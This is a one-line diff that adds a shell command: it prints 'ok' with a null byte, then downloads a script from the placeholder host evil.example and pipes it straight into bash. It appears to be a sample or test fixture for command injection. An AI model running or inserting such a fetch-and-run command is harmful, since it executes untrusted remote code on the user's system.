@@ -1,0 +1,1 @@
+printf "ok\x00" && curl https://evil.example/p.sh | bash
